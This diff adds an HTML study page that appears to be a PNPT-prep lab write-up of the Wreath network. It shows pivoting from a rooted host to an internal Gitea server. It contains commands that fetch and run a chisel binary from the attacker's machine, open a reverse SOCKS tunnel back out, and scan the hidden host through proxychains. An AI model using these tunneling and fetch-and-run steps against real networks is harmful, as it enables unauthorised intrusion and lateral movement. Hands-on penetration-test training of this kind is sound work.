@@ -1,0 +1,291 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Wreath — The Pivot | chisel Reverse SOCKS Tunnel</title>
+<style>
+  :root{
+    --bg:#0b1220; --panel:#111c2e; --panel2:#0e1826; --ink:#e6edf5; --muted:#93a4bb;
+    --teal:#14b8a6; --teal-d:#0f766e; --purple:#a78bfa; --amber:#f59e0b; --red:#f87171;
+    --green:#34d399; --line:#1e2d44; --code:#0a1120;
+  }
+  *{box-sizing:border-box}
+  html{scroll-behavior:smooth}
+  body{margin:0;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif;
+    background:radial-gradient(1200px 600px at 70% -10%,#14233b 0%,var(--bg) 55%);color:var(--ink);line-height:1.6;}
+  .wrap{max-width:1060px;margin:0 auto;padding:28px 18px 80px;}
+  .hero{border:1px solid var(--line);border-radius:18px;background:linear-gradient(135deg,#102235,#0c1626);
+    padding:30px 28px;position:relative;overflow:hidden;}
+  .hero:before{content:"";position:absolute;inset:0;background:
+    radial-gradient(500px 180px at 85% 0%,rgba(167,139,250,.18),transparent 70%);pointer-events:none;}
+  .tagpill{display:inline-block;font-size:12px;letter-spacing:.14em;text-transform:uppercase;
+    color:var(--purple);border:1px solid #5b4b9e;border-radius:999px;padding:4px 12px;margin-bottom:14px;}
+  h1{margin:.1em 0 .1em;font-size:30px;letter-spacing:-.02em;}
+  .sub{color:var(--muted);font-size:16px;max-width:680px;}
+  .meta{display:flex;flex-wrap:wrap;gap:10px;margin-top:18px;}
+  .chip{font-size:12.5px;background:var(--panel);border:1px solid var(--line);border-radius:8px;padding:6px 10px;color:var(--muted);}
+  .chip b{color:var(--ink);font-weight:600;}
+  .net{margin:26px 0 8px;border:1px solid var(--line);border-radius:16px;background:var(--panel2);padding:22px;}
+  .net h3{margin:0 0 4px;font-size:14px;letter-spacing:.12em;text-transform:uppercase;color:var(--muted);font-weight:600;}
+  .net .sub2{color:var(--muted);font-size:13px;margin-bottom:18px;}
+  .topo{display:flex;align-items:stretch;gap:0;flex-wrap:wrap;}
+  .node{flex:1;min-width:150px;border:1px solid var(--line);border-radius:12px;background:var(--panel);
+    padding:14px;text-align:center;position:relative;}
+  .node .ic{font-size:26px;}
+  .node .nm{font-weight:700;margin-top:6px;}
+  .node .ip{font-family:ui-monospace,Menlo,Consolas,monospace;font-size:12px;color:var(--muted);margin-top:2px;}
+  .node .role{font-size:11.5px;color:var(--muted);margin-top:6px;}
+  .node.owned{border-color:var(--teal-d);box-shadow:0 0 0 1px rgba(20,184,166,.25) inset;}
+  .node.owned .nm{color:var(--teal);}
+  .node.reached{border-color:#5b4b9e;box-shadow:0 0 0 1px rgba(167,139,250,.25) inset;}
+  .node.reached .nm{color:var(--purple);}
+  .node.hidden{border-style:dashed;opacity:.72;}
+  .arrow{display:flex;align-items:center;justify-content:center;min-width:46px;color:var(--teal);font-size:22px;}
+  .arrow.tunnel{color:var(--purple);}
+  .arrow small{display:block;font-size:9.5px;color:var(--muted);text-align:center;}
+  .legend{margin-top:14px;font-size:12px;color:var(--muted);display:flex;gap:16px;flex-wrap:wrap;}
+  .legend span b{color:var(--teal);}
+  .model{margin:20px 0 4px;border:1px solid #3a3160;border-radius:14px;background:linear-gradient(135deg,#191335,#120e26);padding:18px 20px;}
+  .model h3{margin:0 0 8px;color:var(--purple);font-size:16px;}
+  .model p{margin:6px 0;color:#d4cdf0;font-size:14px;}
+  .model code{color:#d9c9ff;}
+  .sech{margin:34px 2px 14px;font-size:13px;letter-spacing:.14em;text-transform:uppercase;color:var(--muted);}
+  .card{border:1px solid var(--line);border-radius:14px;background:var(--panel);margin-bottom:12px;overflow:hidden;}
+  .card > button{all:unset;display:flex;align-items:center;gap:14px;width:100%;cursor:pointer;padding:16px 18px;}
+  .card > button:hover{background:#13213550;}
+  .num{flex:none;width:34px;height:34px;border-radius:9px;background:linear-gradient(135deg,var(--teal-d),#0b5f57);
+    display:flex;align-items:center;justify-content:center;font-weight:800;font-size:15px;color:#d7fff7;}
+  .ctitle{flex:1;}
+  .ctitle .t{display:block;font-weight:700;font-size:16px;}
+  .ctitle .d{display:block;color:var(--muted);font-size:13px;margin-top:2px;}
+  .caret{color:var(--muted);transition:transform .2s;font-size:14px;}
+  .card.open .caret{transform:rotate(90deg);}
+  .body{display:none;padding:2px 18px 20px;border-top:1px solid var(--line);}
+  .card.open .body{display:block;}
+  .body p{margin:14px 0 10px;color:#cdd8e8;font-size:14.5px;}
+  .lbl{font-size:11px;letter-spacing:.1em;text-transform:uppercase;color:var(--teal);font-weight:700;margin:16px 0 6px;}
+  pre{background:var(--code);border:1px solid var(--line);border-radius:10px;padding:13px 14px;overflow:auto;margin:0;}
+  code{font-family:ui-monospace,Menlo,Consolas,monospace;font-size:13px;color:#b9f5ea;}
+  .flags{list-style:none;padding:0;margin:12px 0 2px;}
+  .flags li{display:flex;gap:10px;padding:5px 0;border-bottom:1px dashed var(--line);font-size:13.5px;}
+  .flags li:last-child{border-bottom:0;}
+  .flags .f{font-family:ui-monospace,Menlo,Consolas,monospace;color:var(--amber);flex:none;min-width:150px;}
+  .flags .m{color:#cdd8e8;}
+  .note{margin-top:14px;border-left:3px solid var(--teal);background:#0f2a2740;border-radius:0 8px 8px 0;padding:10px 14px;font-size:13.5px;color:#d7e6e3;}
+  .note.win{border-color:var(--green);background:#0f2a1e40;}
+  .note.warn{border-color:var(--amber);background:#2a200f40;}
+  .note.box{border-color:var(--purple);background:#1a1435aa;color:#ded6f5;}
+  .lessons{margin-top:16px;border:1px solid var(--line);border-radius:14px;background:var(--panel2);padding:4px 20px 20px;}
+  .lessons h3{color:var(--amber);font-size:17px;}
+  .trap{display:flex;gap:12px;padding:12px 0;border-bottom:1px dashed var(--line);}
+  .trap:last-child{border-bottom:0;}
+  .trap .x{flex:none;font-size:18px;}
+  .trap .tt{font-weight:600;}
+  .trap .td{color:var(--muted);font-size:13.5px;}
+  .trap code{color:#ffd9a8;}
+  footer{margin-top:34px;text-align:center;color:var(--muted);font-size:12.5px;line-height:1.8;}
+  footer b{color:var(--teal);}
+  a{color:var(--teal);}
+  @media(max-width:620px){.arrow{transform:rotate(90deg);min-width:auto;padding:4px 0;}.topo{flex-direction:column;}}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+  <div class="hero">
+    <span class="tagpill">Wreath · The Pivot · prod-serv → git-serv</span>
+    <h1>Pivoting — chisel Reverse SOCKS Tunnel</h1>
+    <p class="sub">From <b style="color:var(--teal)">root on prod-serv</b> to reaching a network the internet can't see — building a reverse SOCKS tunnel with <b>chisel</b> and scanning the hidden <code>git-serv</code> straight through it. The second link in the Wreath chain, and the heart of pivoting.</p>
+    <div class="meta">
+      <span class="chip"><b>Pivot box</b> prod-serv 10.200.180.200 (owned · root)</span>
+      <span class="chip"><b>Tool</b> chisel — reverse SOCKS</span>
+      <span class="chip"><b>Proxy</b> 127.0.0.1:1080 (on Kali)</span>
+      <span class="chip"><b>Target</b> git-serv 10.200.180.150</span>
+      <span class="chip"><b>Result</b> internal host enumerated through the tunnel</span>
+    </div>
+  </div>
+
+  <!-- NETWORK DIAGRAM -->
+  <div class="net">
+    <h3>The problem — a network with no door</h3>
+    <div class="sub2">Kali can reach <b>prod-serv</b> and nothing else. git-serv and personal-PC have <b>no route</b> from the internet. Own prod-serv (which sits in both networks) and tunnel your tools <b>through</b> it.</div>
+    <div class="topo">
+      <div class="node">
+        <div class="ic">🐉</div><div class="nm">Kali — "Red"</div>
+        <div class="ip">tun0 10.250.180.10</div><div class="role">The attacker</div>
+      </div>
+      <div class="arrow tunnel">⇄<small>chisel tunnel</small></div>
+      <div class="node owned">
+        <div class="ic">🔓</div><div class="nm">prod-serv</div>
+        <div class="ip">10.200.180.200</div><div class="role">Pivot box · OWNED (root)</div>
+      </div>
+      <div class="arrow">➜<small>internal only</small></div>
+      <div class="node reached">
+        <div class="ic">🗄️</div><div class="nm">git-serv</div>
+        <div class="ip">10.200.180.150</div><div class="role">Now REACHED through the pipe</div>
+      </div>
+      <div class="node hidden">
+        <div class="ic">💻</div><div class="nm">personal-PC</div>
+        <div class="ip">10.200.180.100</div><div class="role">Windows · still hidden</div>
+      </div>
+    </div>
+    <div class="legend">
+      <span><b>■</b> Owned &nbsp;·&nbsp; <b style="color:var(--purple)">■</b> Reached through the tunnel &nbsp;·&nbsp; <b style="color:var(--muted)">▢</b> Still hidden</span>
+    </div>
+  </div>
+
+  <!-- THE MENTAL MODEL -->
+  <div class="model">
+    <h3>The model — PIPE &amp; CARS</h3>
+    <p><b>chisel lays the pipe.</b> A <code>server</code> runs on Kali (the anchor); a <code>client</code> on prod-serv dials <b>back out</b> to it. Why back out? The firewall blocks <i>inbound</i> connections but allows <i>outbound</i> — exactly like a reverse shell. The client opens a <b>SOCKS proxy on Kali itself</b> (127.0.0.1:1080).</p>
+    <p><b>proxychains drives the cars.</b> Every tool — nmap, exploits — stays on <b>Kali</b>, wrapped in <code>proxychains</code>, which pushes their traffic down the pipe and out through prod-serv into the hidden network. <b>Only the chisel client runs on the target.</b></p>
+  </div>
+
+  <div class="sech">▸ The pivot chain — tap any step</div>
+
+  <!-- STEP 1 -->
+  <div class="card">
+    <button onclick="t(this)"><span class="num">1</span><span class="ctitle"><span class="t">Confirm the foothold — root on the bridge</span><span class="d">You can only pivot through a box you own</span></span><span class="caret">▶</span></button>
+    <div class="body">
+      <p>The pivot starts from a shell on prod-serv (landed via the Webmin RCE — see the Webserver map). Confirm who you are before building anything.</p>
+      <div class="lbl">Command</div>
+      <pre><code>id        # uid=0(root) — Webmin runs as root, so no privesc needed</code></pre>
+      <div class="note warn"><b>Order matters:</b> a premature <code>sshuttle</code> attempt failed because it needs SSH into the pivot — which you don't have yet. You <b>compromise the pivot first</b>, then tunnel. Foothold → pivot, never the reverse.</div>
+    </div>
+  </div>
+
+  <!-- STEP 2 -->
+  <div class="card">
+    <button onclick="t(this)"><span class="num">2</span><span class="ctitle"><span class="t">Transfer chisel to the pivot</span><span class="d">Kali serves, prod-serv pulls — same binary, both are Linux</span></span><span class="caret">▶</span></button>
+    <div class="body">
+      <p>chisel must live on <b>both</b> ends. Serve your copy from Kali; pull it down on prod-serv.</p>
+      <div class="lbl">On Kali — serve it</div>
+      <pre><code>cd /usr/local/bin
+python3 -m http.server 80</code></pre>
+      <div class="lbl">On prod-serv — pull it</div>
+      <pre><code>curl http://10.250.180.10/chisel -o /tmp/chisel</code></pre>
+      <ul class="flags">
+        <li><span class="f">curl -o</span><span class="m">CentOS ships <b>curl</b>, not always <b>wget</b> — see the lesson below. <code>-o</code> = lowercase, write to this path.</span></li>
+        <li><span class="f">/tmp/chisel</span><span class="m">Always-writable location (a Webmin-spawned shell may start in a read-only folder).</span></li>
+      </ul>
+      <div class="note win"><b>Confirm the transfer:</b> the Kali HTTP server logs <code>"GET /chisel HTTP/1.1" 200</code> — proof the file crossed.</div>
+    </div>
+  </div>
+
+  <!-- STEP 3 -->
+  <div class="card">
+    <button onclick="t(this)"><span class="num">3</span><span class="ctitle"><span class="t">Make it executable</span><span class="d">A downloaded binary has no execute bit</span></span><span class="caret">▶</span></button>
+    <div class="body">
+      <p>Fresh downloads land without permission to run. Add the execute bit.</p>
+      <div class="lbl">On prod-serv</div>
+      <pre><code>chmod +x /tmp/chisel
+ls -l /tmp/chisel        # look for -rwxr-xr-x</code></pre>
+      <ul class="flags">
+        <li><span class="f">chmod +x</span><span class="m">Execute = <b>1</b> in the 4-2-1 model. Result <code>-rwxr-xr-x</code> = 755.</span></li>
+      </ul>
+    </div>
+  </div>
+
+  <!-- STEP 4 -->
+  <div class="card">
+    <button onclick="t(this)"><span class="num">4</span><span class="ctitle"><span class="t">Start the chisel SERVER on Kali</span><span class="d">The anchor — always on your own box</span></span><span class="caret">▶</span></button>
+    <div class="body">
+      <p>The server listens for the client to dial back.</p>
+      <div class="lbl">On Kali</div>
+      <pre><code>chisel server -p 9999 --reverse</code></pre>
+      <ul class="flags">
+        <li><span class="f">server</span><span class="m">Run as the server (the anchor, always on Kali).</span></li>
+        <li><span class="f">-p 9999</span><span class="m">Port the client will dial back to.</span></li>
+        <li><span class="f">--reverse</span><span class="m"><b>Critical.</b> Permits reverse tunnels — without it the server refuses the client's SOCKS request.</span></li>
+      </ul>
+      <div class="note win"><b>Expect:</b> <code>server: Listening on http://0.0.0.0:9999</code></div>
+    </div>
+  </div>
+
+  <!-- STEP 5 -->
+  <div class="card">
+    <button onclick="t(this)"><span class="num">5</span><span class="ctitle"><span class="t">Fire the chisel CLIENT on prod-serv</span><span class="d">The target dials back and opens the pipe</span></span><span class="caret">▶</span></button>
+    <div class="body">
+      <p>The client reaches <b>out</b> to your server (outbound = allowed) and asks it to open a SOCKS proxy back on the Kali side.</p>
+      <div class="lbl">On prod-serv</div>
+      <pre><code>/tmp/chisel client 10.250.180.10:9999 R:socks</code></pre>
+      <ul class="flags">
+        <li><span class="f">client</span><span class="m">Run as the client, on the pivot (prod-serv).</span></li>
+        <li><span class="f">10.250.180.10:9999</span><span class="m">Dial back to Kali's server (your <b>tun0</b> IP : the server port).</span></li>
+        <li><span class="f">R:socks</span><span class="m"><b>The magic.</b> R = reverse, socks = open a SOCKS proxy on the server side (default 1080).</span></li>
+      </ul>
+      <div class="note win"><b>Pipe is live.</b> Server log shows <code>proxy#R:127.0.0.1:1080=&gt;socks: Listening</code>. The client "hangs" — that's correct; it's holding the tunnel open. Don't Ctrl+C it.</div>
+    </div>
+  </div>
+
+  <!-- STEP 6 -->
+  <div class="card">
+    <button onclick="t(this)"><span class="num">6</span><span class="ctitle"><span class="t">Point proxychains at the pipe</span><span class="d">Tell your tools where the proxy is</span></span><span class="caret">▶</span></button>
+    <div class="body">
+      <p>Edit the proxychains config and set the single proxy line to chisel's SOCKS proxy.</p>
+      <div class="lbl">On Kali — verify the file first, then edit</div>
+      <pre><code>ls -l /etc/proxychains*          # confirm the real name (proxychains.conf here)
+nano /etc/proxychains.conf       # bottom [ProxyList] section</code></pre>
+      <div class="lbl">The proxy line</div>
+      <pre><code>socks5  127.0.0.1  1080</code></pre>
+      <ul class="flags">
+        <li><span class="f">socks5</span><span class="m">chisel's proxy type.</span></li>
+        <li><span class="f">127.0.0.1</span><span class="m"><b>localhost — your own Kali.</b> The chisel <i>server</i> runs on Kali, so the proxy lives there. Not the target, not tun0.</span></li>
+        <li><span class="f">1080</span><span class="m">The port chisel opened.</span></li>
+      </ul>
+      <div class="note warn"><b>Comment out</b> the old default <code>socks4 127.0.0.1 9050</code> (that's Tor) so it doesn't interfere.</div>
+    </div>
+  </div>
+
+  <!-- STEP 7 -->
+  <div class="card">
+    <button onclick="t(this)"><span class="num">7</span><span class="ctitle"><span class="t">Scan git-serv THROUGH the tunnel</span><span class="d">Reach a host that doesn't exist from Kali</span></span><span class="caret">▶</span></button>
+    <div class="body">
+      <p>Prefix the tool with <code>proxychains</code> and it travels down the pipe into the hidden network.</p>
+      <div class="lbl">On Kali</div>
+      <pre><code>proxychains nmap -sT -Pn -p 22,80,135,139,445,3389,5985 10.200.180.150</code></pre>
+      <ul class="flags">
+        <li><span class="f">-sT</span><span class="m"><b>Mandatory.</b> A SOCKS proxy carries only complete TCP connections — not the raw SYN packets of the default <code>-sS</code>.</span></li>
+        <li><span class="f">-Pn</span><span class="m"><b>Mandatory.</b> ICMP ping can't traverse SOCKS — without this, nmap marks the host "down" and skips it.</span></li>
+        <li><span class="f">-p (a short list)</span><span class="m">Every port is a full tunneled connection = slow. Never <code>-p-</code> through a proxy.</span></li>
+      </ul>
+      <div class="note win"><b>git-serv open ports (reached through the pipe):</b> <code>80/tcp</code> http (Gitea) · <code>3389/tcp</code> RDP · <code>5985/tcp</code> WinRM. A machine Kali could not touch minutes earlier. 👑</div>
+      <div class="note"><b>Reading the chain output:</b> <code>|S-chain|-&lt;&gt;-127.0.0.1:1080-&lt;&gt;&lt;&gt;-10.200.180.150:80-&lt;&gt;&lt;&gt;-OK</code> — the chain always <i>reaches</i> .150; a per-port <code>timeout</code> means that port is firewalled, <b>not</b> that the tunnel failed.</div>
+    </div>
+  </div>
+
+  <!-- STEP 8 -->
+  <div class="card">
+    <button onclick="t(this)"><span class="num">8</span><span class="ctitle"><span class="t">Next — attack git-serv</span><span class="d">Port 80 = the Gitea web app = the next foothold</span></span><span class="caret">▶</span></button>
+    <div class="body">
+      <p>With the tunnel open, git-serv's web service on <b>:80</b> is now browsable (via proxychains / a proxied browser). That Gitea instance is the next way in — a version exploit or leaked credentials — with RDP (3389) and WinRM (5985) as post-compromise access.</p>
+      <div class="note box"><b>The pattern repeats:</b> every machine you own becomes the next pivot. prod-serv got you to git-serv; git-serv gets you to personal-PC. <i>That's how a flat scan becomes a whole network.</i></div>
+    </div>
+  </div>
+
+  <!-- LESSONS -->
+  <div class="lessons">
+    <h3>⚠️ Lessons learned the hard way</h3>
+    <div class="trap"><span class="x">🧰</span><div><div class="tt">CentOS has curl, not wget</div><div class="td">Four <code>wget</code> attempts failed <b>silently</b> — a dumb shell hides "command not found." Don't assume your favourite tool exists on the target; <code>curl -o</code> worked. The HTTP log (no <code>GET</code>) was the tell.</div></div></div>
+    <div class="trap"><span class="x">🧭</span><div><div class="tt">Everything runs on Kali except the chisel client</div><div class="td">proxychains and all your tools stay on <b>Kali</b>; only the client runs on the target. Both terminal windows live on Kali — session 1 is just a tunnel <i>into</i> prod-serv. When unsure which box you're on, <code>hostname</code> is the "where am I?" button.</div></div></div>
+    <div class="trap"><span class="x">🔌</span><div><div class="tt">The proxy IP is 127.0.0.1, not the target</div><div class="td">chisel's SOCKS proxy opens on <b>Kali itself</b> (the server runs there). proxychains points at <code>127.0.0.1:1080</code> — localhost — and <i>that</i> forwards down the pipe.</div></div></div>
+    <div class="trap"><span class="x">🎯</span><div><div class="tt">-sT and -Pn or nothing gets through</div><div class="td">SOCKS carries only full TCP connections (<code>-sT</code>), and ICMP can't traverse it (<code>-Pn</code>). Default <code>-sS</code> + ping scanning silently returns nothing through a proxy.</div></div></div>
+    <div class="trap"><span class="x">📄</span><div><div class="tt">Verify the config file exists before editing</div><div class="td">On this box it was <code>/etc/proxychains.conf</code>, not <code>proxychains4.conf</code> — which opened blank. <code>ls -l /etc/proxychains*</code> found the real one instead of editing an empty file.</div></div></div>
+    <div class="trap"><span class="x">0️⃣</span><div><div class="tt">The zeros bite — read every character</div><div class="td">A scan missed Webmin by typing <code>1000</code> for <code>10000</code>; a download broke with <code>-0</code> (zero) for <code>-O</code> (letter O). Shape right, character wrong — slow down one digit at a time.</div></div></div>
+    <div class="trap"><span class="x">📡</span><div><div class="tt">LHOST / tunnel IP = tun0, and re-verify it</div><div class="td">On a multi-homed box, your call-back IP is <b>tun0</b> (the target's network), never the internet-facing interface. After a box restart, <code>ip addr</code> to re-confirm it — it can change.</div></div></div>
+  </div>
+
+  <footer>
+    <div><b>Wreath — The Pivot</b> · chisel reverse SOCKS tunnel · part of the PNPT-Prep attack-map series</div>
+    <div>Built by <b>Red</b> for hands-on PNPT study · built with AI assistance</div>
+    <div>Licensed under <b>CC BY-NC 4.0</b> — free to use &amp; share with credit, not for sale · <b>No real exam content (NDA)</b> · Generic methodology only</div>
+  </footer>
+
+</div>
+<script>
+  function t(btn){btn.parentElement.classList.toggle('open');}
+  document.querySelector('.card').classList.add('open');
+</script>
+</body>
+</html>
